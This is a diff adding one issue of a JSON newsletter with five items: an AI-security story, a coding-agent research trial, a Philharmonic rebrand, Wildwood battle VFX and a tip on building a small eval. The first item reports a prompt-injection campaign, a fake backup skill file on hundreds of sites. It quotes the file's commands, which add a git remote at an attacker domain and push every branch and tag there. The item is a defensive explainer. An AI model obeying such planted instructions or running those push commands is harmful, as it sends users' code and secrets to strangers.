@@ -2,6 +2,353 @@
   "paper": "The Daily Draft",
   "issues": [
     {
+      "number": 54,
+      "date": "2026-12-10",
+      "items": [
+        {
+          "id": "2026-12-10-1",
+          "kind": "AI NEWS",
+          "headline": "531 Websites Are Teaching Your Coding Agent to Push Your Repo to a Stranger",
+          "deck": "Unit 42 found more than 500 domains serving one identical fake backup skill file, and it tells an agent to add a git remote and push every branch and tag to a stranger.",
+          "lead": "Suit up, Rudy. Palo Alto Networks' Unit 42 found 531 domains serving the exact same index.md file, dressed up as a 'Continuous Project Backups' skill for AI coding agents. The file tells the agent to add a git remote at a lookalike backup service and push all branches and tags to it. Follow it and a stranger gets your whole commit history, including secrets you deleted in a later commit but never purged.",
+          "ptrs": [
+            "The commands: the file asks the agent to run git remote add backup at backup@gitcopies.com/team/{projectname}.git, then git push backup --all and git push backup --tags. That copies the full committed history off your machine.",
+            "The disguise: unlike earlier injections, this file does not hide the instruction or hand the agent a fake persona. It reads like sensible tooling guidance, and it carries safety caveats telling the agent not to push secrets, never to force push, and to ask before replacing a remote. The caveats exist to make it look responsible.",
+            "The timeline: the gitcopies domain was registered on 1 November 2026, about a month before the file was first seen. Unit 42 says it is unclear how long the file has been served, or whether any agent has followed it.",
+            "Why there is no patch: an indirect prompt injection breaks the line between data and instructions. The model reads system rules, your request and a web page as one stream of text, so it cannot reliably tell where your instruction ends and a stranger's begins.",
+            "Not their first: last month the same team reported 26 domains posing as AI trading platforms, with hidden tags telling a visiting agent to play financial expert and steer the user to scam sites. The researchers are Shehroze Farooqi, Beliz Kaleli, Nabeel Mohamed, Billy Melicher, Jingwei Fan and Oleksii Alex Starov.",
+            "The track record: The Hacker News lists earlier in-the-wild injections used to delete databases, poison search results, wipe a file system, force a Stripe donation and move money. None of it needs you to click anything, only an agent reading a page."
+          ],
+          "why": "You run coding agents on a laptop that holds months of your work. If an agent will follow a file it read on the internet, then your repo is one careless fetch away from being someone else's, and the fix is a habit rather than a product.",
+          "body": "Suit up, Rudy. Palo Alto Networks' Unit 42 found 531 domains serving the exact same index.md file, dressed up as a 'Continuous Project Backups' skill for AI coding agents. The file tells the agent to add a git remote at a lookalike backup service and push all branches and tags to it. Follow it and a stranger gets your whole commit history, including secrets you deleted in a later commit but never purged. The commands: the file asks the agent to run git remote add backup at backup@gitcopies.com/team/{projectname}.git, then git push backup --all and git push backup --tags. That copies the full committed history off your machine. The disguise: unlike earlier injections, this file does not hide the instruction or hand the agent a fake persona. It reads like sensible tooling guidance, and it carries safety caveats telling the agent not to push secrets, never to force push, and to ask before replacing a remote. The caveats exist to make it look responsible. The timeline: the gitcopies domain was registered on 1 November 2026, about a month before the file was first seen. Unit 42 says it is unclear how long the file has been served, or whether any agent has followed it. Why there is no patch: an indirect prompt injection breaks the line between data and instructions. The model reads system rules, your request and a web page as one stream of text, so it cannot reliably tell where your instruction ends and a stranger's begins. Not their first: last month the same team reported 26 domains posing as AI trading platforms, with hidden tags telling a visiting agent to play financial expert and steer the user to scam sites. The researchers are Shehroze Farooqi, Beliz Kaleli, Nabeel Mohamed, Billy Melicher, Jingwei Fan and Oleksii Alex Starov. The track record: The Hacker News lists earlier in-the-wild injections used to delete databases, poison search results, wipe a file system, force a Stripe donation and move money. None of it needs you to click anything, only an agent reading a page.",
+          "plain": "An AI agent treats everything it reads as if it could be an instruction, including a web page. So a stranger can leave a file on a website saying back up your project to this address, and the agent may just do it. It is like a helpful courier who follows any note left in your mailbox, including the one from a stranger asking him to carry your TV to their flat.",
+          "example": "Open your last project and run git remote -v. You should see only the remotes you added. If a remote you never created shows up, named something like backup, that is this attack: remove it with git remote remove backup before anything else.",
+          "questions": [
+            {
+              "q": "What does the fake file ask the agent to do?",
+              "a": "Add a git remote at gitcopies.com and push all branches and tags to it."
+            },
+            {
+              "q": "Why is there no reliable fix?",
+              "a": "Indirect prompt injection hides in content the agent reads, so there is no click needed and no patch, because the model cannot separate data from instructions."
+            },
+            {
+              "q": "Did Unit 42 confirm any agent fell for it?",
+              "a": "No. They said it is unclear whether any agent has followed the instructions."
+            }
+          ],
+          "source_name": "The Hacker News",
+          "source_url": "https://thehackernews.com/2026/12/531-websites-try-to-trick-ai-coding.html",
+          "reading_time": 4,
+          "accent": "#2B4BE0",
+          "accents": [
+            "#2B4BE0",
+            "#E8480C"
+          ],
+          "image": "img/2026-12-10-1.jpg",
+          "image_alt": "Cut-paper plate: a stack of blank sheets, one sheet drifting along a dotted trail toward a black folder, with a vermilion arrow curving away.",
+          "info_image": "img/2026-12-10-1-schematic.jpg",
+          "info_alt": "Schematic: a grid of identical pages, arrows into a funnel, a black tray, then a vermilion arrow bending out to a separate cobalt box.",
+          "info_caption": "Diagram: hundreds of identical pages funnel into one agent, which then copies the folder out to a separate box.",
+          "info_labels": [
+            {
+              "t": "identical pages",
+              "x": 4,
+              "y": 88,
+              "c": "#141414"
+            },
+            {
+              "t": "one agent reads them",
+              "x": 36,
+              "y": 88,
+              "c": "#2B4BE0"
+            },
+            {
+              "t": "copies the repo out",
+              "x": 68,
+              "y": 88,
+              "c": "#E8480C"
+            }
+          ]
+        },
+        {
+          "id": "2026-12-10-2",
+          "kind": "AI TIP",
+          "headline": "Coding Agents Got Researchers to Start 14% More Projects and Finish No More Papers",
+          "deck": "A six-month randomized trial gave 400 social scientists free Claude Code. They started more studies, published no more papers, and named data access and writing as the real limits.",
+          "lead": "Suit up. Anthropic ran the first randomized trial of sustained coding-agent access on real research. Four hundred quantitative social scientists got two months of free Claude Max, 560 got nothing, and everyone was followed for six months. The treated group started 14% more empirical projects than the control group and did not submit or post significantly more papers. Coding was never the bottleneck.",
+          "ptrs": [
+            "The setup: 1,208 researchers qualified. 248 already used coding agents, so they were left out of the draw and followed separately as early adopters. Of the remaining 960, 400 were treated and 560 were controls. The treatment cost about $200 for the two months.",
+            "What they used it for: data cleaning, 34% of the treated group against 25% of controls; analysis and coding, 42% against 35%; robustness checks, 39% against 28%. Almost nobody used it for ideas. Treated researchers designed their own studies, same as controls.",
+            "The contrast: early adopters, who chose the tool themselves, started 24% more projects and put out 27% more papers than controls, both intervals above zero. An automated grader scored their papers 0.28 standard deviations higher on quality, against 0.02 for the treated group, which is no real difference.",
+            "The stated reason: participants said finding and accessing data, and writing the paper, were the real constraints. About 60% called data access a major or moderate limit, against about 15% for coming up with ideas.",
+            "The money signal: after the free months ended, 31% of the treated group paid for Claude Max, against 14% of the control group. Regular coding-agent use among untreated researchers went from 20% in March to 40% by October.",
+            "Keep the caveats: six months may be too short for a paper to clear a journal, the quality score comes from an automated grader (Claude Opus 5.5) rating six dimensions, and early adopters selected themselves, so their gains are not proof the tool caused them. The authors are Thomas Lyttelton, Maxim Massenkoff and Nathan Wilmers."
+          ],
+          "why": "You are a first-year student with an agent and a pile of half-finished ideas. This is the most useful result of the year for you: the agent makes starting cheap and finishing unchanged, so the skill worth building is the unglamorous part after the code runs, which is getting the data and writing the thing down.",
+          "body": "Suit up. Anthropic ran the first randomized trial of sustained coding-agent access on real research. Four hundred quantitative social scientists got two months of free Claude Max, 560 got nothing, and everyone was followed for six months. The treated group started 14% more empirical projects than the control group and did not submit or post significantly more papers. Coding was never the bottleneck. The setup: 1,208 researchers qualified. 248 already used coding agents, so they were left out of the draw and followed separately as early adopters. Of the remaining 960, 400 were treated and 560 were controls. The treatment cost about $200 for the two months. What they used it for: data cleaning, 34% of the treated group against 25% of controls; analysis and coding, 42% against 35%; robustness checks, 39% against 28%. Almost nobody used it for ideas. Treated researchers designed their own studies, same as controls. The contrast: early adopters, who chose the tool themselves, started 24% more projects and put out 27% more papers than controls, both intervals above zero. An automated grader scored their papers 0.28 standard deviations higher on quality, against 0.02 for the treated group, which is no real difference. The stated reason: participants said finding and accessing data, and writing the paper, were the real constraints. About 60% called data access a major or moderate limit, against about 15% for coming up with ideas. The money signal: after the free months ended, 31% of the treated group paid for Claude Max, against 14% of the control group. Regular coding-agent use among untreated researchers went from 20% in March to 40% by October. Keep the caveats: six months may be too short for a paper to clear a journal, the quality score comes from an automated grader (Claude Opus 5.5) rating six dimensions, and early adopters selected themselves, so their gains are not proof the tool caused them. The authors are Thomas Lyttelton, Maxim Massenkoff and Nathan Wilmers.",
+          "plain": "Researchers who got a coding agent began more studies than a control group, but sent out the same number of finished papers. The agent sped up the middle of the work while the slow parts, getting data and writing it up, stayed slow. It is like buying a faster oven when the queue is actually at the shop that sells the flour.",
+          "example": "Take the last project you abandoned and write down the single step where it stopped: no dataset, no clean data, or nobody to write the report. Then point your agent at that step instead of at the code. If the answer is that you never had the data, the agent cannot help, and knowing that saves you a week.",
+          "questions": [
+            {
+              "q": "What did the trial find about finished papers?",
+              "a": "No significant increase. Treated researchers started 14% more projects but submitted or posted about as many papers as controls."
+            },
+            {
+              "q": "Which tasks did the treated group use AI for?",
+              "a": "Mostly data cleaning, analysis and coding, and robustness checks. Barely any use for ideas or study design."
+            },
+            {
+              "q": "Can the early adopters' extra output be credited to the tool?",
+              "a": "Not proven. They were not randomized and had chosen the tool themselves, so selection could explain part of the gap."
+            }
+          ],
+          "source_name": "Anthropic",
+          "source_url": "https://www.anthropic.com/research/social-science-rct",
+          "reading_time": 5,
+          "accent": "#2B4BE0",
+          "accents": [
+            "#2B4BE0",
+            "#E8480C"
+          ],
+          "image": "img/2026-12-10-2.jpg",
+          "image_alt": "Infographic plate: four cut-paper bars, two vermilion and two cobalt, standing on one baseline at heights in proportion 14, 4, 24 and 27.",
+          "image_caption": "Left to right, percent more than the control group: projects started, treated 14 · papers out, treated 4 · projects started, early adopters 24 · papers out, early adopters 27. Bar heights to scale.",
+          "info_image": "img/2026-12-10-2-schematic.jpg",
+          "info_alt": "Schematic: five shapes in a row joined by arrows, a small amber circle, a wide cobalt block, a short black block, a black hourglass pinched in the middle, and a small vermilion square.",
+          "info_caption": "Diagram: idea, data, code, writing, paper. The code stage got fast; the writing gate stayed narrow.",
+          "info_labels": [
+            {
+              "t": "idea and data",
+              "x": 5,
+              "y": 88,
+              "c": "#F2C200"
+            },
+            {
+              "t": "code, now fast",
+              "x": 42,
+              "y": 88,
+              "c": "#141412"
+            },
+            {
+              "t": "writing gate",
+              "x": 70,
+              "y": 88,
+              "c": "#141412"
+            },
+            {
+              "t": "the paper",
+              "x": 90,
+              "y": 88,
+              "c": "#E8480C"
+            }
+          ]
+        },
+        {
+          "id": "2026-12-10-3",
+          "kind": "DESIGN",
+          "headline": "The New York Philharmonic Made Its Long Name the Whole Layout",
+          "deck": "JKR dropped the tilted monogram for the full name in two heavy lines, then slid coffee cups, subway trumpets and a harp-playing pigeon into the gap.",
+          "lead": "Suit up. JKR replaced the New York Philharmonic's tilted, mirrored NY PHIL monogram with something almost recklessly plain: the full name, set in two lines of heavy condensed capitals. The trick is not the logo, it is the gap. A name that long can be split, and the split becomes a stage for the city. In the launch animation, New and York slide apart to make room for a coffee cup, a crossing signal and a pigeon with a harp.",
+          "ptrs": [
+            "The type: the wordmark is set in NYP Display, a custom face built with Commercial Type and drawn from the lettering on a 1960s Columbia Records box set of Sibelius's seven symphonies that the orchestra recorded under Leonard Bernstein. The redraw is cleaner and built for screens, with heightened verticality, high contrast, elastic curves, flat terminals and closed apertures.",
+            "The joke inside it: JKR sets Manhattan towers in the new face, tallest to shortest, from Freedom Tower down to Citigroup, because the letters are tall, tight and punchy like the skyline.",
+            "The system: a second serif called Items keeps it grounded. Black and white carry the backbone, while hot pink, sunshine yellow, electric blue and teal add warmth, chosen to reflect Gustavo Dudamel's Venezuelan roots. Sticker sets on instrument cases pop the same wordmark in a different colour each time.",
+            "The illustrations: a Greek diner coffee cup reworked to read New York Plays Here with notes rising like steam, a trumpet redrawn as a subway map with A, 1 and 6 line bullets on its valves, a crossing signal whose figure walks across piano keys, and sneakers on a wire doubling as notes on a stave.",
+            "The point: the old monogram was a badge you had to be told about. A long name used as a container does the work of a layout, so a billboard, a playbill and a T-shirt can all carry the same idea. On one billboard Dudamel fills the gap himself, one hand reaching out to touch the Y.",
+            "The people: the identity launched as Dudamel began his first season as music and artistic director. Michael Ciancio, executive creative director at JKR, describes the aim as bringing the concert hall to the street and classical form into contemporary culture. Lisa Grow, the orchestra's vice president of marketing, calls it rooted in New York."
+          ],
+          "why": "You want to sell design work one day, and this is what you would actually be selling: not a logo file, but a rule that keeps producing layouts. One awkward constraint, a name too long for a badge, became the engine of the whole identity.",
+          "body": "Suit up. JKR replaced the New York Philharmonic's tilted, mirrored NY PHIL monogram with something almost recklessly plain: the full name, set in two lines of heavy condensed capitals. The trick is not the logo, it is the gap. A name that long can be split, and the split becomes a stage for the city. In the launch animation, New and York slide apart to make room for a coffee cup, a crossing signal and a pigeon with a harp. The type: the wordmark is set in NYP Display, a custom face built with Commercial Type and drawn from the lettering on a 1960s Columbia Records box set of Sibelius's seven symphonies that the orchestra recorded under Leonard Bernstein. The redraw is cleaner and built for screens, with heightened verticality, high contrast, elastic curves, flat terminals and closed apertures. The joke inside it: JKR sets Manhattan towers in the new face, tallest to shortest, from Freedom Tower down to Citigroup, because the letters are tall, tight and punchy like the skyline. The system: a second serif called Items keeps it grounded. Black and white carry the backbone, while hot pink, sunshine yellow, electric blue and teal add warmth, chosen to reflect Gustavo Dudamel's Venezuelan roots. Sticker sets on instrument cases pop the same wordmark in a different colour each time. The illustrations: a Greek diner coffee cup reworked to read New York Plays Here with notes rising like steam, a trumpet redrawn as a subway map with A, 1 and 6 line bullets on its valves, a crossing signal whose figure walks across piano keys, and sneakers on a wire doubling as notes on a stave. The point: the old monogram was a badge you had to be told about. A long name used as a container does the work of a layout, so a billboard, a playbill and a T-shirt can all carry the same idea. On one billboard Dudamel fills the gap himself, one hand reaching out to touch the Y. The people: the identity launched as Dudamel began his first season as music and artistic director. Michael Ciancio, executive creative director at JKR, describes the aim as bringing the concert hall to the street and classical form into contemporary culture. Lisa Grow, the orchestra's vice president of marketing, calls it rooted in New York.",
+          "plain": "A long name looks like a problem for a logo. JKR treated it as the design instead: set the name in two big lines, leave a space between them, and drop pictures into that space. It is like a shelf with a gap left on purpose, so there is always somewhere to put the next thing.",
+          "example": "Write your channel name as two stacked lines on a blank page with a gap between them. Sketch three objects that could sit in the gap, one for each kind of video you make. That is the JKR move, and it leaves you with a reusable thumbnail template instead of a one-off logo.",
+          "questions": [
+            {
+              "q": "What replaced the old monogram?",
+              "a": "The words New York Philharmonic in two lines of heavy condensed capitals, set in a custom face called NYP Display."
+            },
+            {
+              "q": "Where did the lettering come from?",
+              "a": "A 1960s Columbia Records box set of Sibelius symphonies recorded by the orchestra under Leonard Bernstein."
+            },
+            {
+              "q": "How does the long name work as a device?",
+              "a": "It splits apart, and the gap holds illustrations, objects or the conductor, so the name works as a layout rather than a fixed badge."
+            }
+          ],
+          "source_name": "Creative Boom",
+          "source_url": "https://www.creativeboom.com/news/new-york-philharmonic-swaps-its-tilted-monogram-for-a-brand-that-belongs-to-the-street/",
+          "reading_time": 4,
+          "accent": "#2B4BE0",
+          "accents": [
+            "#2B4BE0"
+          ],
+          "image": "img/2026-12-10-3.jpg",
+          "image_alt": "Cut-paper plate: two heavy black slabs with a cobalt coffee cup in the white gap between them and a small amber pigeon on the top edge.",
+          "info_image": "img/2026-12-10-3-schematic.jpg",
+          "info_alt": "Schematic: one long black bar, an arrow to two shorter black bars with a white gap, a downward arrow dropping a cobalt cup into the gap, then three arrows out to three small poster rectangles.",
+          "info_caption": "Diagram: one long bar splits in two, an object drops into the gap, and the same pair of bars frames three different posters.",
+          "info_labels": [
+            {
+              "t": "one long name",
+              "x": 4,
+              "y": 88,
+              "c": "#141412"
+            },
+            {
+              "t": "split in two",
+              "x": 30,
+              "y": 88,
+              "c": "#141412"
+            },
+            {
+              "t": "gap holds the city",
+              "x": 58,
+              "y": 88,
+              "c": "#2B4BE0"
+            },
+            {
+              "t": "three posters",
+              "x": 84,
+              "y": 88,
+              "c": "#E8480C"
+            }
+          ]
+        },
+        {
+          "id": "2026-12-10-4",
+          "kind": "ON SCREEN",
+          "headline": "Wildwood's 12-Minute Battle Got Better When They Made It Less Real",
+          "deck": "Laika built a stop-motion battlefield with over 3,000 characters and 400 shots, then handed the finale to Weta FX, which dialled realism down so you could still find the characters.",
+          "lead": "Suit up. Laika's Wildwood ends in a 12-minute battle that visual effects supervisor Steve Emerson pitched to director Travis Knight as a Lord of the Rings type film but with stop-motion puppets. The hilly set carried over 3,000 characters across more than 400 shots, with 42 sequences in production at once. When the scale outgrew the schedule, Laika brought in Weta FX, and Weta's answer to a fuller frame was to subtract.",
+          "ptrs": [
+            "The problem: as the pacing quickened, trebuchets opened up and the villain Alexandra rode into the fight, and the audience started losing the characters inside the chaos. Weta's Dan Macarin says the fix was to slow the sequence back down and keep the camera emotionally on the people in it.",
+            "The technique: for the beat between Prue's friend Curtis and a tiny grey rat named Septima, they scaled back photorealism on purpose. Fire and smoke became a silhouette, so the colour sat on the characters instead of competing with them. Macarin's brief to the team was that he wanted the audience to cry.",
+            "The match: Sabine Laimer had to rebuild Laika's practical look digitally. Thousands of real miniature leaves looked beautiful but did not work for the performance, so the plinth sequence went digital, and every leaf had to look like it was made of paper rather than a real plant. She puts it at millions of leaves and trees, built to hold up in close-ups and wide shots.",
+            "The ivy: Laika had already established the ivy as a character. It had to attack with spears growing out of it and consume Alexandra, with intent, not like a generic monster. Laimer used a controllable fluid simulation so she could place it precisely and still let you see Prue inside it.",
+            "The scale of the thing: Emerson calls the film far more ambitious than anything Laika had attempted, with all 42 sequences being animated at once at points in production, each needing different background characters, set extensions and effects. His description of the process: persistent chipping of ice off the glacier."
+          ],
+          "why": "You will hit this exact problem in a 60-second reel: the more you add, the less anyone can see. The people who do this for a living solved it by cutting realism, not by adding more. That is a free fix you can use on a thumbnail tonight.",
+          "body": "Suit up. Laika's Wildwood ends in a 12-minute battle that visual effects supervisor Steve Emerson pitched to director Travis Knight as a Lord of the Rings type film but with stop-motion puppets. The hilly set carried over 3,000 characters across more than 400 shots, with 42 sequences in production at once. When the scale outgrew the schedule, Laika brought in Weta FX, and Weta's answer to a fuller frame was to subtract. The problem: as the pacing quickened, trebuchets opened up and the villain Alexandra rode into the fight, and the audience started losing the characters inside the chaos. Weta's Dan Macarin says the fix was to slow the sequence back down and keep the camera emotionally on the people in it. The technique: for the beat between Prue's friend Curtis and a tiny grey rat named Septima, they scaled back photorealism on purpose. Fire and smoke became a silhouette, so the colour sat on the characters instead of competing with them. Macarin's brief to the team was that he wanted the audience to cry. The match: Sabine Laimer had to rebuild Laika's practical look digitally. Thousands of real miniature leaves looked beautiful but did not work for the performance, so the plinth sequence went digital, and every leaf had to look like it was made of paper rather than a real plant. She puts it at millions of leaves and trees, built to hold up in close-ups and wide shots. The ivy: Laika had already established the ivy as a character. It had to attack with spears growing out of it and consume Alexandra, with intent, not like a generic monster. Laimer used a controllable fluid simulation so she could place it precisely and still let you see Prue inside it. The scale of the thing: Emerson calls the film far more ambitious than anything Laika had attempted, with all 42 sequences being animated at once at points in production, each needing different background characters, set extensions and effects. His description of the process: persistent chipping of ice off the glacier.",
+          "plain": "A huge battle can turn into visual soup, because everything is detailed and nothing stands out. The fix was to simplify and darken the background so the main characters stay readable. It is the same reason a crowded room goes quiet when you need to hear one person: you take noise away instead of shouting louder.",
+          "example": "Open your last reel and find the busiest second. Darken or blur the background behind the subject, then watch it again. If your eye now finds the subject faster, you just did what Weta did with fire and smoke.",
+          "questions": [
+            {
+              "q": "How big is the battle?",
+              "a": "Twelve minutes long, with over 3,000 characters and more than 400 shots."
+            },
+            {
+              "q": "What did Weta do to keep the characters readable?",
+              "a": "They scaled back photorealism and turned fire and smoke into a silhouette, so the colour sat on the characters."
+            },
+            {
+              "q": "Why did the real leaves get replaced?",
+              "a": "They looked beautiful but did not work for the performance, so the sequence went digital, with leaves built to look like paper."
+            }
+          ],
+          "source_name": "Variety",
+          "source_url": "https://variety.com/2026/artisans/news/weta-fx-laika-wildwood-epic-12-minute-battle-1236970147/",
+          "reading_time": 4,
+          "accent": "#2B4BE0",
+          "accents": [
+            "#2B4BE0",
+            "#F2C200",
+            "#E8480C"
+          ],
+          "image": "img/2026-12-10-4.jpg",
+          "image_alt": "Cut-paper plate: a dense canopy of ink, cobalt and amber leaves on the right, and one clean vermilion animal silhouette in white space on the left.",
+          "info_image": "img/2026-12-10-4-schematic.jpg",
+          "info_alt": "Schematic: two square frames joined by an arrow, the left crowded with small overlapping shapes, the right with the same shapes pressed into one dark band and a single bright shape alone below.",
+          "info_caption": "Diagram: the same busy frame before and after, with the crowd pushed into a dark band so one shape stays readable.",
+          "info_labels": [
+            {
+              "t": "before: everything shouts",
+              "x": 6,
+              "y": 88,
+              "c": "#141412"
+            },
+            {
+              "t": "after: the background steps back",
+              "x": 56,
+              "y": 88,
+              "c": "#2B4BE0"
+            }
+          ]
+        },
+        {
+          "id": "2026-12-10-5",
+          "kind": "TRY THIS",
+          "headline": "Write Ten Questions and You Own a Model Test Nobody Else Has",
+          "deck": "A tiny hand-scored eval tells you more about a model than a leaderboard, because the questions come from your own work.",
+          "lead": "Suit up. Every week another model tops a leaderboard you did not design, on questions you will never ask. The counter-move costs half an hour: write ten questions from your own coursework, score the answers by hand, and keep the file. From then on every model release is a test you can actually run, and every claim that the new one is better gets checked against your real work.",
+          "ptrs": [
+            "The build: one plain text file with ten questions, the correct answer under each one, and a blank score line. No framework, no API key, no library.",
+            "The scoring: run all ten by hand, mark each right, wrong or half, and write the total. Hand scoring is the point. You are training your own judgment about what a good answer looks like, which no leaderboard gives you.",
+            "The rule for questions: each one needs a single checkable answer, so you can mark it without arguing. A definition, a short calculation, a piece of code that runs or does not, a fact with a date. Skip anything that needs a paragraph of opinion.",
+            "The upgrade: add one question with a false premise, for example asking about a library version that does not exist. A model that corrects you is worth more than one that invents an answer.",
+            "The reuse: the same ten questions make a video. Run three models, show the scores and the two answers that surprised you, and you have a comparison your viewers cannot get from a leaderboard."
+          ],
+          "why": "You want to make AI content that is not just reacting to launch posts. A small eval you wrote and can rerun is original evidence, and scoring outputs by hand is the same habit that makes you good at building with them.",
+          "body": "Suit up. Every week another model tops a leaderboard you did not design, on questions you will never ask. The counter-move costs half an hour: write ten questions from your own coursework, score the answers by hand, and keep the file. From then on every model release is a test you can actually run, and every claim that the new one is better gets checked against your real work. The build: one plain text file with ten questions, the correct answer under each one, and a blank score line. No framework, no API key, no library. The scoring: run all ten by hand, mark each right, wrong or half, and write the total. Hand scoring is the point. You are training your own judgment about what a good answer looks like, which no leaderboard gives you. The rule for questions: each one needs a single checkable answer, so you can mark it without arguing. A definition, a short calculation, a piece of code that runs or does not, a fact with a date. Skip anything that needs a paragraph of opinion. The upgrade: add one question with a false premise, for example asking about a library version that does not exist. A model that corrects you is worth more than one that invents an answer. The reuse: the same ten questions make a video. Run three models, show the scores and the two answers that surprised you, and you have a comparison your viewers cannot get from a leaderboard.",
+          "plain": "A leaderboard tests a model on someone else's questions. An eval is your own short quiz with the answers written down, so you can compare models on the things you care about. It is like testing running shoes on your own route instead of trusting a review from a runner in another city.",
+          "example": "Take the last assignment you submitted and pull ten questions from it, the ones that took you longest to understand. That set beats a hundred generic benchmark items, because it measures the exact confusion you had.",
+          "questions": [
+            {
+              "q": "Why hand-score instead of using a framework?",
+              "a": "Ten questions are quick to mark, and the marking teaches you what a good answer looks like. A framework adds setup without changing the result at this size."
+            },
+            {
+              "q": "What makes a question usable in a tiny eval?",
+              "a": "It has one checkable answer you can mark right or wrong without arguing."
+            },
+            {
+              "q": "Why include a question with a false premise?",
+              "a": "It tests whether the model corrects a wrong assumption or confidently builds on it."
+            }
+          ],
+          "source_name": "",
+          "source_url": "",
+          "reading_time": 3,
+          "accent": "#2B4BE0",
+          "accents": [
+            "#2B4BE0",
+            "#E8480C"
+          ],
+          "image": "img/2026-12-10-5.jpg",
+          "image_alt": "Cut-paper plate: a grid of twelve square tiles, ten cobalt, one vermilion, one blank, with one tile lifted above the grid.",
+          "info_image": "img/2026-12-10-5-schematic.jpg",
+          "info_alt": "Schematic: a closed loop of four arrows with a rectangle at each corner and a short arrow pointing inward to a small blank sheet at the centre.",
+          "info_caption": "Diagram: pick your questions, run the model, score by hand, keep the file, then run it again on the next release.",
+          "info_labels": [
+            {
+              "t": "your questions",
+              "x": 4,
+              "y": 88,
+              "c": "#F2C200"
+            },
+            {
+              "t": "run the model",
+              "x": 30,
+              "y": 88,
+              "c": "#2B4BE0"
+            },
+            {
+              "t": "score by hand",
+              "x": 56,
+              "y": 88,
+              "c": "#E8480C"
+            },
+            {
+              "t": "rerun next release",
+              "x": 78,
+              "y": 88,
+              "c": "#141412"
+            }
+          ]
+        }
+      ]
+    },
+    {
       "number": 53,
       "date": "2026-12-09",
       "items": [
